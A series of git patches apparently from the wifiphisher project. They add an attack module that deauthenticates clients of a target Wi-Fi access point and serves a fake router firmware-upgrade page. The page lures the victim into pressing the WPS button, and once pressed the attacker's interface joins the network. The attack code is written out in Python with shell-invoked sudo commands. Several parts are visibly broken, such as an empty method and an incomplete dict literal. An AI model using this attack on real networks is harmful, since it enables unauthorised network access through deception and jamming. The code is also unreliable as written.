@@ -1,0 +1,1490 @@
+From e3f7d952e9d4b2877f74fe3d1be5f6cb745b98b6 Mon Sep 17 00:00:00 2001
+From: splinter <splint@protonmail.com>
+Date: Wed, 22 Mar 2017 18:10:09 +0100
+Subject: [PATCH 1/7] Added everything to the new branch
+
+---
+ wifiphisher/common/attacks.py                 | 241 ++++++++++++++++++
+ wifiphisher/common/phishinghttp.py            |   1 +
+ wifiphisher/common/phishingpage.py            |  34 ++-
+ .../firmware-upgrade/index.html               |   2 +-
+ wifiphisher/pywifiphisher.py                  |  35 ++-
+ 5 files changed, 308 insertions(+), 5 deletions(-)
+ create mode 100644 wifiphisher/common/attacks.py
+
+diff --git a/wifiphisher/common/attacks.py b/wifiphisher/common/attacks.py
+new file mode 100644
+index 00000000..f578579c
+--- /dev/null
++++ b/wifiphisher/common/attacks.py
+@@ -0,0 +1,241 @@
++from wifiphisher.common.constants import *
++import time, threading, socket, fcntl, struct, json
++
++class Load(object):
++    pass
++
++class Manage(object):
++
++    """
++    This class is used to determine which attack has been chosen.
++    If the attack isn't valid it will throw an exception :
++    NotValidAttack
++    """
++
++    def __init__(self, attack):
++
++        """
++        Setup the class with all the given arguments.
++
++        :param self: A Manage object.
++        :param attack: Which attack has been chosen.
++        :type self: Manage
++        :type attack: string
++        :return: None
++        """
++
++        self.attack = attack
++        self.attacks = ["wps_pbc"]
++        self.log_file = "/tmp/wifiphisher-attacks.tmp"
++        self.check()
++
++    def check(self):
++
++        """
++        Check which attack has been chosen
++        """
++
++        if not self.attack in self.attacks :
++            raise NotValidAttack(self.attack, self.attacks)
++            #with open(self.log_file, "a+") as log_file:
++            #    log_file.write('[' + T + '*' + W + '] ' + R + "ATTACK ACTIVATED : " +
++            #                   G + self.attack)
++            #    log_file.close()
++            #if self.attack == "wps_pbc":
++            #    wps = WPS_PBC(self.log_file)
++
++    def provide(self):
++
++
++
++class AttackAlreadyRunning(Exception):
++
++    """
++    Exception class to raise if an attack is already running
++    """
++
++    def __init__(self):
++
++        message = ("An attack is currently running, you can't have"
++                    "more than one attack running at the same time!\n")
++
++        Exception.__init__(self, message)
++
++class NotValidAttack(Exception):
++
++    """
++    Exception class to raise if the attack selected doesn't exitst.
++    """
++
++    def __init__(self, attack, attacks):
++
++        self.attack = attack
++        self.attacks = attacks
++        message = ("The attack : "+self.attack+" isn't valid, check if the template\n"
++                    "you are using is passing the right parameter via post request"
++                    "the current attacks available are : \n"+str(self.attacks)+"\n"
++                    "Make sure that in your post request after 'attack-mode=' you have "
++                    "a valid attack")
++
++        Exception.__init__(self, message)
++
++
++class WPS_PBC(object):
++    def __init__(self, log_file):
++
++        """
++        Setup the class with all the given arguments.
++
++        :param self: A WPS_PBC object.
++        :param log_file: The log file where to write outputs.
++        :type self: WPS_PBC
++        :type log_file: string
++        :return: None
++
++        Taking self.bssid, self.iface and self.deauth from Load()
++        """
++
++        self.bssid, self.iface, self.deauth = give
++        self.conf_dir = "/etc/wpa_supplicant.conf"
++        self.log_file = log_file
++        self.core()  #start the attack
++
++    def core(self):
++
++        """
++        This is the core of the attack
++        """
++
++        self.wpa_setup() #setup wpa_supplicant
++        self.listener = threading.Thread(target=self.start_listen)
++        self.listener.start() #start the listener as thread so then we stop it when we're done
++        self.going = True
++        while self.going : #just stay here until going != True
++            continue
++        self.tm.join()  #stop the timer
++        self.listener.join()  #stop the listener
++
++    def wpa_setup(self):
++
++        """Setup"""
++
++        sup = "sudo echo -e \"ctrl_interface=/var/run/wpa_supplicant\\"\
++                "nctrl_interface_group=0\\nupdate_config=1\" > "+self.conf_dir #wpa_supplicant confs
++
++        wpa_set = "sudo wpa_supplicant -B -Dwext -i"+self.iface+" -c"+self.conf_dir #Start wpa_supplicant
++        self.iface_up() #sometimes the iface goes down after wpa_supplicant
++        self.wpa_cli = "sudo wpa_cli -i "+self.iface+" wps_pbc "+self.bssid+" -B" #start listening for wps_pbc
++
++        """Launching the commands"""
++
++        subprocess.call([sup], shell=True)
++        subprocess.call([wpa_set], shell=True)
++        subprocess.call([iface_up], shell=True)
++
++    def start_listen(self):
++
++        """
++        This listener keep running waiting for the victim
++        to press wps button. It will close if it's been
++        waiting for more than 2 mins.
++        ( routers provide the wps_pbc function for max 2 mins )
++        """
++        with open(self.log_file, "a+") as log_file:
++            log_file.write('[' + T + '*' + W + '] ' + R + "listener started")
++            log_file.close()
++        self.stop_deauth() #Stopping the deauth
++        time.sleep(7) #give some time to the AP to come back
++
++        self.tm = threading.Thread(target=self.timer)
++        cli = subprocess.Popen(self.wpa_cli, shell=True, stdout=subprocess.PIPE, \
++                                stdin=subprocess.PIPE, stderr=subprocess.PIPE) #start the wps listener
++        self.tm.start() #start the timer
++
++    def stop_deauth(self):
++
++        """
++        Stop deauthenticating
++        """
++        with open(self.log_file, "a+") as log_file:
++            log_file.write('[' + T + '*' + W + '] ' + R + "deauth stopped")
++            log_file.close()
++        self.deauth.stop_deauthentication()
++
++    def deauth_rest(self):
++
++        """
++        Restart the deauthentication
++        """
++
++        self.deauth.deauthenticate()
++
++    def iface_up(self):
++
++        """
++        If the interface goes down
++        """
++
++        subprocess.call(["sudo ifconfig "+self.iface+" up"], shell=True)
++
++    def timer(self):
++
++        """
++        This timer counts how many seconds passed
++        from the start point, it checks if it's been more
++        than two mins and if we are connected to the
++        victim's AP.
++        If it's been 2 mins or more stop everything.
++        """
++        with open(self.log_file, "a+") as log_file:
++            log_file.write('[' + T + '*' + W + '] ' + R + "timer started")
++            log_file.close()
++        secs = 0
++        while secs < 120 : #while it's been less than 2mins
++            ip = self.check_ip() #check if we got an ip from the AP
++            if not ip:
++                time.sleep(1)
++                secs += 1.2
++            else :
++                self.done() #if we did we're done
++        self.stop() #it's been more than 2mins
++
++
++    def check_ip(self):
++
++        """
++        Check if we got an ip from the vitcim's AP
++        """
++
++        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
++        while 1:
++            try :
++                ip = socket.inet_ntoa(fcntl.ioctl(
++                    s.fileno(),
++                    0x8915,
++                    struct.pack('256s', self.iface[:15])
++                )[20:24])
++                break
++            except IOError as e:
++                if e.errno == 99:  #if we didn't get the ip return False
++                    return False
++                elif e.errno == 19: #if iface is down for some reasons
++                    self.iface_up()
++                    continue
++                else :
++                    return False
++        return ip #return the ip we got
++
++    def stop(self):
++
++        """
++        The stop function it's different from the done()
++        function because this runs only when 2mins are passed
++        and we are still not connected to the victim's AP.
++        This restart the deauthentication process and change
++        the variable self.going to stop the attack.
++        """
++        with open(self.log_file, "a+") as log_file:
++            log_file.write('[' + T + '*' + W + '] ' + R + "stopped")
++            log_file.close()
++        self.deauth_rest()
++        self.going = False
+diff --git a/wifiphisher/common/phishinghttp.py b/wifiphisher/common/phishinghttp.py
+index bdf83ecd..56ae663f 100644
+--- a/wifiphisher/common/phishinghttp.py
++++ b/wifiphisher/common/phishinghttp.py
+@@ -7,6 +7,7 @@
+ logging.getLogger('tornado.access').disabled = True
+ logging.getLogger('tornado.general').disabled = True
+ from wifiphisher.common.constants import *
++import wifiphisher.common.attacks as attacks
+ 
+ template = False
+ terminate = False
+diff --git a/wifiphisher/common/phishingpage.py b/wifiphisher/common/phishingpage.py
+index cc2a154f..9ff18c43 100644
+--- a/wifiphisher/common/phishingpage.py
++++ b/wifiphisher/common/phishingpage.py
+@@ -28,7 +28,7 @@ def config_section_map(config_file, section):
+         try:
+             dict1[option] = config.get(section, option)
+         except:
+-            dict1[option] = None
++            dict1[option] = False
+     return dict1
+ 
+ 
+@@ -58,14 +58,19 @@ def __init__(self, name):
+ 
+         config_path = os.path.join(PHISHING_PAGES_DIR, name, 'config.ini')
+         info = config_section_map(config_path, 'info')
++        attack = config_section_map(config_path, 'attack')
+ 
+         self._name = name
+         self._display_name = info['name']
+         self._description = info['description']
+         self._payload = False
++        self._attack = False
+         if 'payloadpath' in info:
+             self._payload = info['payloadpath']
+ 
++        if attack :
++            self._attack = attack['attack-name']
++
+         self._path = PHISHING_PAGES_DIR + self._name.lower() + "/"
+         self._path_static = PHISHING_PAGES_DIR + self._name.lower() + "/static/"
+ 
+@@ -130,6 +135,33 @@ def has_payload(self):
+             return True
+         return False
+ 
++    def has_attack(self):
++
++        """
++        Return whether the template use an attack.
++
++        :param self: A PhishingTemplate object
++        :type self: PhishingTemplate
++        :return: boolean if there's an attack
++        :rtype: bool
++        """
++
++        if self._attack:
++            return True
++        return False
++
++    def get_attack_name(self):
++        """
++        Return the name of the attack.
++
++        :param self: A PhishingTemplate object
++        :type self: PhishingTemplate
++        :return: attack name
++        :rtype: string
++        """
++
++        return self._attack
++
+     def get_description(self):
+         """
+         Return the description of the template.
+diff --git a/wifiphisher/data/phishing-pages/firmware-upgrade/index.html b/wifiphisher/data/phishing-pages/firmware-upgrade/index.html
+index bf196a9f..86b8d8d6 100644
+--- a/wifiphisher/data/phishing-pages/firmware-upgrade/index.html
++++ b/wifiphisher/data/phishing-pages/firmware-upgrade/index.html
+@@ -152,7 +152,7 @@ <h2 class="text-center" style="color:CornflowerBlue">Firmware Upgrade</h2>
+ 
+ 3. NO LIABILITY.
+ 
+-In no event shall {{ target_ap_vendor }} Company or any other party which has been involved in the creation, production, or delivery of the {{ target_ap_vendor }} Firmware/Software/Drivers be liable for any damages whatsoever arising from or related to this Software License Agreement or the {{ target_ap_vendor }} Firmware/Software/Drivers, including, without limitation, direct, indirect, consequential, incidental or special damages or losses , including but not limited to damages for lost profits or losses resulting from business interruption or loss of data, regardless of the form of action or legal theory under which the liability may be asserted, even if advised of the possibility or likelihood of such damages. 
++In no event shall {{ target_ap_vendor }} Company or any other party which has been involved in the creation, production, or delivery of the {{ target_ap_vendor }} Firmware/Software/Drivers be liable for any damages whatsoever arising from or related to this Software License Agreement or the {{ target_ap_vendor }} Firmware/Software/Drivers, including, without limitation, direct, indirect, consequential, incidental or special damages or losses , including but not limited to damages for lost profits or losses resulting from business interruption or loss of data, regardless of the form of action or legal theory under which the liability may be asserted, even if advised of the possibility or likelihood of such damages.
+        </textarea>
+         <div class="checkbox">
+           <label><input type="checkbox" id="check-box" onclick="checkBoxStatus()">I Agree With Above Terms And Conditions</label>
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 1fbeb9d0..eb509ce1 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -23,6 +23,7 @@
+ import wifiphisher.common.interfaces as interfaces
+ import wifiphisher.common.firewall as firewall
+ import wifiphisher.common.accesspoint as accesspoint
++import wifiphisher.common.attacks as attacks
+ 
+ # Fixes UnicodeDecodeError for ESSIDs
+ reload(sys)
+@@ -37,7 +38,11 @@
+ def parse_args():
+     # Create the arguments
+     parser = argparse.ArgumentParser()
+-
++    parser.add_argument(
++        "-s",
++        "--skip",
++        help="Skip deauthing this MAC address. Example: -s 00:11:BB:33:44:AA"
++    )
+     parser.add_argument(
+         "-jI",
+         "--jamminginterface",
+@@ -61,7 +66,11 @@ def parse_args():
+               "Example: -iI ppp0"
+               )
+     )
+-
++    parser.add_argument(
++        "-t",
++        "--timeinterval",
++        help=("Choose the time interval between DEAUTH packets being sent")
++    )
+     parser.add_argument(
+         "-dP",
+         "--deauthpackets",
+@@ -71,7 +80,13 @@ def parse_args():
+               "packets to the AP: -dP 2"
+               )
+     )
+-
++    parser.add_argument(
++        "-d",
++        "--directedonly",
++        help=("Skip the deauthentication packets to the broadcast address of" +
++              "the access points and only send them to client/AP pairs"
++              ),
++        action='store_true')
+     parser.add_argument(
+         "-nJ",
+         "--nojamming",
+@@ -717,10 +732,20 @@ def start(self):
+             mon_iface.set_channel(int(channel))
+ 
+             # start deauthenticating all client on target access point
++
+             deauthentication = deauth.Deauthentication(ap_mac,
+                                                        mon_iface.get_name())
+             deauthentication.deauthenticate()
+ 
++        if template.has_attack():
++            attack_name = template.get_attack_name()
++            manage_attack = attacks.Manage(attack_name)
++            might = {"deauth-object":deauthentication, "deauth_iface":mon_iface.get_name(),
++                    "target_bssid":ap_mac, "ap_iface":}
++        #global give
++        #Passing in variables and objects we need in the attacks section
++        #give = attacks.Load(ap_mac, mon_iface.get_name(), deauthentication)
++        #give = give.get_loaded()
+         # Main loop.
+         try:
+             term = Terminal()
+@@ -749,6 +774,10 @@ def start(self):
+                         if os.path.isfile('/tmp/wifiphisher-webserver.tmp'):
+                             proc = check_output(['tail', '-5', '/tmp/wifiphisher-webserver.tmp'])
+                             print term.move(18,0) + proc
++                        print term.move(25,0) + term.blue("Attack logs: ")
++                        if os.path.isfile('/tmp/wifiphisher-attacks.tmp'): #Reading attack logs
++                            proc = check_output(['tail', '-5', '/tmp/wifiphisher-attacks.tmp'])
++                            print term.move(26,0) + proc
+                         if phishinghttp.terminate and args.quitonsuccess:
+                             raise KeyboardInterrupt
+         except KeyboardInterrupt:
+
+From e346c21556c60bb41e0b2e2fd7015f391b5d1c62 Mon Sep 17 00:00:00 2001
+From: splinter <splint@protonmail.com>
+Date: Wed, 22 Mar 2017 20:20:44 +0100
+Subject: [PATCH 2/7] Removing timer and adding a way to pass objects to the
+ attacks
+
+---
+ wifiphisher/common/attacks.py | 188 ++++++++++++++++++++++------------
+ wifiphisher/pywifiphisher.py  |  23 +++--
+ 2 files changed, 140 insertions(+), 71 deletions(-)
+
+diff --git a/wifiphisher/common/attacks.py b/wifiphisher/common/attacks.py
+index f578579c..d223f10a 100644
+--- a/wifiphisher/common/attacks.py
++++ b/wifiphisher/common/attacks.py
+@@ -1,8 +1,6 @@
+ from wifiphisher.common.constants import *
+ import time, threading, socket, fcntl, struct, json
+ 
+-class Load(object):
+-    pass
+ 
+ class Manage(object):
+ 
+@@ -32,56 +30,60 @@ def __init__(self, attack):
+     def check(self):
+ 
+         """
+-        Check which attack has been chosen
++        Check which attack has been chosen, if the attack
++        is not valid raise NotValidAttack()
+         """
+ 
+         if not self.attack in self.attacks :
+             raise NotValidAttack(self.attack, self.attacks)
+-            #with open(self.log_file, "a+") as log_file:
+-            #    log_file.write('[' + T + '*' + W + '] ' + R + "ATTACK ACTIVATED : " +
+-            #                   G + self.attack)
+-            #    log_file.close()
+-            #if self.attack == "wps_pbc":
+-            #    wps = WPS_PBC(self.log_file)
+ 
+     def provide(self):
+ 
++        """
++        Returns what is needed for the attack to run
+ 
++        :param self: A Manage object
++        :type self: Manage
++        :return: what is needed for the attack to run
++        :rtype: list
++        """
+ 
+-class AttackAlreadyRunning(Exception):
+-
+-    """
+-    Exception class to raise if an attack is already running
+-    """
+-
+-    def __init__(self):
+-
+-        message = ("An attack is currently running, you can't have"
+-                    "more than one attack running at the same time!\n")
+-
+-        Exception.__init__(self, message)
++        self.needs = "all"
++        if self.attack == "wps_pbc":
++            #pay attention to this order when you create an attack because this is the
++            #the order that you're gonna recieve as parameter in your attack.
++            #see WPS_PBC as example
++            self.needs = ["deauth-object", "deauth_iface", "target_bssid"]
+ 
+-class NotValidAttack(Exception):
++        return self.needs
+ 
+-    """
+-    Exception class to raise if the attack selected doesn't exitst.
+-    """
++    def run(self, needs):
+ 
+-    def __init__(self, attack, attacks):
++        """
++        This function start the attack passing as parameter
++        what it got from pywifiphisher, if some parameter that
++        are necessary for the attack to run are empty, None, or False
++        raise the exception : DidNotProvide()
++        If you are creating an attack make sure that your object has
++        a start() function!
++        """
+ 
+-        self.attack = attack
+-        self.attacks = attacks
+-        message = ("The attack : "+self.attack+" isn't valid, check if the template\n"
+-                    "you are using is passing the right parameter via post request"
+-                    "the current attacks available are : \n"+str(self.attacks)+"\n"
+-                    "Make sure that in your post request after 'attack-mode=' you have "
+-                    "a valid attack")
++        self.recv_needs = needs #Needs recieved from pywifiphisher
++        for need in self.recv_needs : #Check if they're valid
++            if not need or need == "" or need is None :
++                raise DidNotProvide(self.needs, self.recv_needs)
+ 
+-        Exception.__init__(self, message)
++        self.attack_name = self.attack
++        if self.attack_name == "wps_pbc":
++            self.attack == WPS_PBC(self.needs, self.log_file)
+ 
++        with open(self.log_file, "a+") as log_file: #Writing a log
++            log_file.write('[' + T + '*' + W + '] ' + R + "ATTACK ACTIVATED : " +
++                           G + self.attack_name)
++        self.attack.start() #Start the attack
+ 
+ class WPS_PBC(object):
+-    def __init__(self, log_file):
++    def __init__(self, needs, log_file):
+ 
+         """
+         Setup the class with all the given arguments.
+@@ -95,12 +97,11 @@ def __init__(self, log_file):
+         Taking self.bssid, self.iface and self.deauth from Load()
+         """
+ 
+-        self.bssid, self.iface, self.deauth = give
++        self.deauth, self.iface, self.bssid = needs[0], needs[1], needs[2]
+         self.conf_dir = "/etc/wpa_supplicant.conf"
+         self.log_file = log_file
+-        self.core()  #start the attack
+ 
+-    def core(self):
++    def start(self):
+ 
+         """
+         This is the core of the attack
+@@ -140,25 +141,21 @@ def start_listen(self):
+         waiting for more than 2 mins.
+         ( routers provide the wps_pbc function for max 2 mins )
+         """
+-        with open(self.log_file, "a+") as log_file:
+-            log_file.write('[' + T + '*' + W + '] ' + R + "listener started")
+-            log_file.close()
++
+         self.stop_deauth() #Stopping the deauth
+         time.sleep(7) #give some time to the AP to come back
+ 
+-        self.tm = threading.Thread(target=self.timer)
++        self.tm = threading.Thread(target=self.check_if_connected)
+         cli = subprocess.Popen(self.wpa_cli, shell=True, stdout=subprocess.PIPE, \
+                                 stdin=subprocess.PIPE, stderr=subprocess.PIPE) #start the wps listener
+-        self.tm.start() #start the timer
++        self.tm.start() #start checking if we are connected
+ 
+     def stop_deauth(self):
+ 
+         """
+         Stop deauthenticating
+         """
+-        with open(self.log_file, "a+") as log_file:
+-            log_file.write('[' + T + '*' + W + '] ' + R + "deauth stopped")
+-            log_file.close()
++
+         self.deauth.stop_deauthentication()
+ 
+     def deauth_rest(self):
+@@ -177,33 +174,51 @@ def iface_up(self):
+ 
+         subprocess.call(["sudo ifconfig "+self.iface+" up"], shell=True)
+ 
+-    def timer(self):
++    def check_if_connected(self):
+ 
+         """
+-        This timer counts how many seconds passed
+-        from the start point, it checks if it's been more
+-        than two mins and if we are connected to the
+-        victim's AP.
+-        If it's been 2 mins or more stop everything.
++        This function will keep checking if we
++        are successfully connected to the target AP
+         """
+-        with open(self.log_file, "a+") as log_file:
+-            log_file.write('[' + T + '*' + W + '] ' + R + "timer started")
+-            log_file.close()
+-        secs = 0
+-        while secs < 120 : #while it's been less than 2mins
++
++        while 1:
+             ip = self.check_ip() #check if we got an ip from the AP
+             if not ip:
+                 time.sleep(1)
+-                secs += 1.2
+             else :
+-                self.done() #if we did we're done
+-        self.stop() #it's been more than 2mins
++                self.done()
++
++    #def timer(self):
++
++    #    """
++    #    This timer counts how many seconds passed
++    #    from the start point, it checks if it's been more
++    #    than two mins and if we are connected to the
++    #    victim's AP.
++    #    If it's been 2 mins or more stop everything.
++    #    """
++
++    #    secs = 0
++    #    while secs < 120 : #while it's been less than 2mins
++    #        ip = self.check_ip() #check if we got an ip from the AP
++    #        if not ip:
++    #            time.sleep(1)
++    #            secs += 1.2
++    #        else :
++    #            self.done() #if we did we're done
++    #    self.stop() #it's been more than 2mins
+ 
+ 
+     def check_ip(self):
+ 
+         """
+-        Check if we got an ip from the vitcim's AP
++        Returns the ip that we got or a False if
++        we are not connected to the target AP
++
++        :param self: A WPS_PBC object
++        :type self: WPS_PBC
++        :return: False or the ip we got
++        :rtype: bool or string
+         """
+ 
+         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+@@ -225,6 +240,21 @@ def check_ip(self):
+                     return False
+         return ip #return the ip we got
+ 
++
++
++    def done(self):
++
++        """
++        This function will prompt a log to the user,
++        set the self.going to False to terminate the attack
++        """
++        
++        with open(self.log_file, "a+") as log_file:
++            log_file.write('[' + T + '*' + W + '] ' + G + "The WPS button has been pressed :" +
++                           Y + "You are now connected to "+self.bssid+" the fake AP is still running\n"+
++                           "but the deauthentication attack and the WPS_PBC attack are not running anymore")
++        self.going = False
++
+     def stop(self):
+ 
+         """
+@@ -234,8 +264,38 @@ def stop(self):
+         This restart the deauthentication process and change
+         the variable self.going to stop the attack.
+         """
+-        with open(self.log_file, "a+") as log_file:
+-            log_file.write('[' + T + '*' + W + '] ' + R + "stopped")
+-            log_file.close()
++
+         self.deauth_rest()
+         self.going = False
++
++
++class AttackAlreadyRunning(Exception):
++
++    """
++    Exception class to raise if an attack is already running
++    """
++
++    def __init__(self):
++
++        message = ("An attack is currently running, you can't have"
++                    "more than one attack running at the same time!\n")
++
++        Exception.__init__(self, message)
++
++class NotValidAttack(Exception):
++
++    """
++    Exception class to raise if the attack selected doesn't exitst.
++    """
++
++    def __init__(self, attack, attacks):
++
++        self.attack = attack
++        self.attacks = attacks
++        message = ("The attack : "+self.attack+" isn't valid, check if the template\n"
++                    "you are using is passing the right parameter via post request"
++                    "the current attacks available are : \n"+str(self.attacks)+"\n"
++                    "Make sure that in your post request after 'attack-mode=' you have "
++                    "a valid attack")
++
++        Exception.__init__(self, message)
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index eb509ce1..877f20cf 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -726,6 +726,8 @@ def start(self):
+         mon_MAC = mon_mac(mon_iface.get_name())
+ 
+         deauthentication = None
++
++        mon_iface_name = mon_iface.get_name()
+         if not args.nojamming:
+             monchannel = channel
+             # set the channel on the deauthenticating interface
+@@ -734,18 +736,25 @@ def start(self):
+             # start deauthenticating all client on target access point
+ 
+             deauthentication = deauth.Deauthentication(ap_mac,
+-                                                       mon_iface.get_name())
++                                                       mon_iface_name)
+             deauthentication.deauthenticate()
++        else :
++            mon_iface_name = False
+ 
+         if template.has_attack():
+             attack_name = template.get_attack_name()
+             manage_attack = attacks.Manage(attack_name)
+-            might = {"deauth-object":deauthentication, "deauth_iface":mon_iface.get_name(),
+-                    "target_bssid":ap_mac, "ap_iface":}
+-        #global give
+-        #Passing in variables and objects we need in the attacks section
+-        #give = attacks.Load(ap_mac, mon_iface.get_name(), deauthentication)
+-        #give = give.get_loaded()
++            might = {"deauth-object":deauthentication, "deauth_iface":mon_iface_name,
++                    "target_bssid":ap_mac, "ap_iface":ap_iface}
++            needs = manage_attack.provide()
++            provide = []
++            for key, value in might :
++                for need in needs :
++                    if key == need :
++                        provide.append(might[need])
++
++            manage_attack.run(provide)
++
+         # Main loop.
+         try:
+             term = Terminal()
+
+From 5a2a23a9e921b5c7e425f762fcb5321b833ab001 Mon Sep 17 00:00:00 2001
+From: splinter <splint@protonmail.com>
+Date: Thu, 23 Mar 2017 19:14:29 +0100
+Subject: [PATCH 3/7] Fixing some stuff and adding a new exception
+
+---
+ wifiphisher/common/attacks.py | 23 +++++++++++++++++------
+ wifiphisher/pywifiphisher.py  |  2 +-
+ 2 files changed, 18 insertions(+), 7 deletions(-)
+
+diff --git a/wifiphisher/common/attacks.py b/wifiphisher/common/attacks.py
+index d223f10a..b7980203 100644
+--- a/wifiphisher/common/attacks.py
++++ b/wifiphisher/common/attacks.py
+@@ -75,7 +75,7 @@ def run(self, needs):
+ 
+         self.attack_name = self.attack
+         if self.attack_name == "wps_pbc":
+-            self.attack == WPS_PBC(self.needs, self.log_file)
++            self.attack == WPS_PBC(self.recv_needs, self.log_file)
+ 
+         with open(self.log_file, "a+") as log_file: #Writing a log
+             log_file.write('[' + T + '*' + W + '] ' + R + "ATTACK ACTIVATED : " +
+@@ -248,7 +248,7 @@ def done(self):
+         This function will prompt a log to the user,
+         set the self.going to False to terminate the attack
+         """
+-        
++
+         with open(self.log_file, "a+") as log_file:
+             log_file.write('[' + T + '*' + W + '] ' + G + "The WPS button has been pressed :" +
+                            Y + "You are now connected to "+self.bssid+" the fake AP is still running\n"+
+@@ -268,7 +268,20 @@ def stop(self):
+         self.deauth_rest()
+         self.going = False
+ 
++class DidNotProvide(Exception):
++
++    """
++    Exception class to raise if the needed variables and
++    objects are not provided
++    """
++
++    def __init__(self, needs, recv_needs):
++
++        message = ("Did not provide the right data for the attack to run, this is what "
++                    "you've provided :\n"+str(recv_needs)+" and this is what it was needed : \n"+
++                    str(needs))
+ 
++        Exception.__init__(self, message)
+ class AttackAlreadyRunning(Exception):
+ 
+     """
+@@ -290,11 +303,9 @@ class NotValidAttack(Exception):
+ 
+     def __init__(self, attack, attacks):
+ 
+-        self.attack = attack
+-        self.attacks = attacks
+-        message = ("The attack : "+self.attack+" isn't valid, check if the template\n"
++        message = ("The attack : "+attack+" isn't valid, check if the template\n"
+                     "you are using is passing the right parameter via post request"
+-                    "the current attacks available are : \n"+str(self.attacks)+"\n"
++                    "the current attacks available are : \n"+str(attacks)+"\n"
+                     "Make sure that in your post request after 'attack-mode=' you have "
+                     "a valid attack")
+ 
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 877f20cf..53cdcef5 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -751,7 +751,7 @@ def start(self):
+             for key, value in might :
+                 for need in needs :
+                     if key == need :
+-                        provide.append(might[need])
++                        provide.append(value)
+ 
+             manage_attack.run(provide)
+ 
+
+From 2935bdf4dfb8a5f6fe1a715fab77696f9a0002f7 Mon Sep 17 00:00:00 2001
+From: root <root@localhost.localdomain>
+Date: Thu, 23 Mar 2017 18:57:08 +0000
+Subject: [PATCH 4/7] Fixed some issues
+
+---
+ wifiphisher/common/attacks.py                 |  19 +++++++++---------
+ .../firmware-upgrade/config.ini               |   5 ++++-
+ .../firmware-upgrade/static/netgear.png       | Bin 0 -> 8691 bytes
+ wifiphisher/pywifiphisher.py                  |   8 +++++---
+ 4 files changed, 18 insertions(+), 14 deletions(-)
+ create mode 100644 wifiphisher/data/phishing-pages/firmware-upgrade/static/netgear.png
+
+diff --git a/wifiphisher/common/attacks.py b/wifiphisher/common/attacks.py
+index b7980203..76268864 100644
+--- a/wifiphisher/common/attacks.py
++++ b/wifiphisher/common/attacks.py
+@@ -1,5 +1,5 @@
+ from wifiphisher.common.constants import *
+-import time, threading, socket, fcntl, struct, json
++import time, threading, socket, fcntl, struct, subprocess
+ 
+ 
+ class Manage(object):
+@@ -73,13 +73,13 @@ def run(self, needs):
+             if not need or need == "" or need is None :
+                 raise DidNotProvide(self.needs, self.recv_needs)
+ 
+-        self.attack_name = self.attack
+-        if self.attack_name == "wps_pbc":
+-            self.attack == WPS_PBC(self.recv_needs, self.log_file)
++        attack_name = self.attack
++        if attack_name == "wps_pbc":
++            self.attack = WPS_PBC(self.recv_needs, self.log_file)
+ 
+         with open(self.log_file, "a+") as log_file: #Writing a log
+             log_file.write('[' + T + '*' + W + '] ' + R + "ATTACK ACTIVATED : " +
+-                           G + self.attack_name)
++                           G + attack_name)
+         self.attack.start() #Start the attack
+ 
+ class WPS_PBC(object):
+@@ -129,9 +129,8 @@ def wpa_setup(self):
+ 
+         """Launching the commands"""
+ 
+-        subprocess.call([sup], shell=True)
+-        subprocess.call([wpa_set], shell=True)
+-        subprocess.call([iface_up], shell=True)
++        subprocess.Popen([sup], shell=True)
++        subprocess.Popen([wpa_set], shell=True)
+ 
+     def start_listen(self):
+ 
+@@ -172,7 +171,7 @@ def iface_up(self):
+         If the interface goes down
+         """
+ 
+-        subprocess.call(["sudo ifconfig "+self.iface+" up"], shell=True)
++        subprocess.Popen(["sudo ifconfig "+self.iface+" up"], shell=True)
+ 
+     def check_if_connected(self):
+ 
+@@ -251,7 +250,7 @@ def done(self):
+ 
+         with open(self.log_file, "a+") as log_file:
+             log_file.write('[' + T + '*' + W + '] ' + G + "The WPS button has been pressed :" +
+-                           Y + "You are now connected to "+self.bssid+" the fake AP is still running\n"+
++                           C + "You are now connected to "+self.bssid+" the fake AP is still running\n"+
+                            "but the deauthentication attack and the WPS_PBC attack are not running anymore")
+         self.going = False
+ 
+diff --git a/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini b/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini
+index e2009a51..32b3b87c 100644
+--- a/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini
++++ b/wifiphisher/data/phishing-pages/firmware-upgrade/config.ini
+@@ -6,4 +6,7 @@ Description: A router configuration page without logos or brands asking for WPA/
+ firmware_version: 1.0.12
+ 
+ # Comment in the line below to override automatic vendor detection
+-# target_ap_vendor: AP_VENDOR
+\ No newline at end of file
++# target_ap_vendor: AP_VENDOR
++
++[attack]
++attack-name : wps_pbc
+diff --git a/wifiphisher/data/phishing-pages/firmware-upgrade/static/netgear.png b/wifiphisher/data/phishing-pages/firmware-upgrade/static/netgear.png
+new file mode 100644
+index 0000000000000000000000000000000000000000..786666267f2a43d72910ca4c36fb92781faba1aa
+GIT binary patch
+literal 8691
+zcmW++1z3|`AANx_Mt9ewyF+OdP$Z?BN#`G=n=x8SKsqHQq)R16iFAza7NrFdkod;8
+zJ&Wh=*`D{_`@84-&N++K)_hKgM~4Rh0HNv&B^?03M4;d6Lcr)}d_ubx^b6QZ?YR<g
+z|8OttC{IO?;JUvs_C$YU?%{#)lq<&%J&5C_s-cXtjzdfVB}5Jipg)5Gs!ED_ev5~B
+z{(gEhR|8$g9jOt(tCkT)DoSn$U1k;yuf``TC;hhuye~&aK$we_`b#EX9SQ`doSIFR
+z7W)mBxrRsjx)-mjn&a@jUQOd=(H3H=a`WJdl0%^lV;z5QZ%GS3!IHOEKR31){1`k_
+z5II}*Ts_PG+x{araP=7pNbx)Cx5VJG%{+`1IdU&LWI5TM9#D?yj<tvLEf)G7>mz0%
+z);u;8zi@wD3rDn>bmWgxlT_OLiImVd#V8&E%77b-2U2uT`ISAd;9)DMr|?7Q<PqQv
+z@bCroX<`~=s*iuoEI2Y_G~+a(1}Q$KfjHfrG^f85J24CJcCePypE|_1REp58P8pEu
